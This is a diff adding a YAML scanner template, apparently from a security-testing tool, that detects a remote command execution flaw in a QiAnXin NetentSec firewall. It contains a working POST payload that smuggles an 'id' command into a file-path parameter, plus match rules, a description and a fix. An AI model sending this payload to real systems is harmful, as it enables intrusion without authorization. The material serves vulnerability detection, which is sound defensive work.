@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0157
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /directdata/direct/router
+    Headers: ""
+    PostData: '{"action":"SSLVPN_Resource","method":"deleteImage","data":[{"data":["/var/www/html/d.txt;id >/var/www/html/test.txt"]}],"type":"rpc","tid":17,"f8839p7rqtj":"="}'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 奇安信网康下一代防火墙directdata存在远程命令执行漏洞
+    Description: |-
+      奇安信网康下一代防火墙（NGFW）是网康科技推出的一款可全面应对网络威胁的高性能应用层防火墙，存在远程命令执行，通过漏洞攻击者可以获取服务器权限。
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="网康下一代防火墙"
+  en:
+    Name: QiAnXin NetentSec Next-Generation Firewall directdata Remote Command Execution Vulnerability
+    Description: |-
+      The QiAnXin NetentSec next-generation firewall (NGFW) is a high-performance application-layer firewall launched by NetentSec Technology that can comprehensively counter network threats. It has a remote command execution vulnerability through which an attacker can obtain server privileges.
+      The payload executes the `id` command (uid=/gid=); the vulnerability is judged when its output signature appears in the response body — an echoed command execution result is hard evidence.
+      The echo signature is short; if the page itself contains the same text, a false positive is possible (manually verify the hit evidence); if the target disables this command or there is no echo, use out-of-band (oob) templates instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="网康下一代防火墙"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
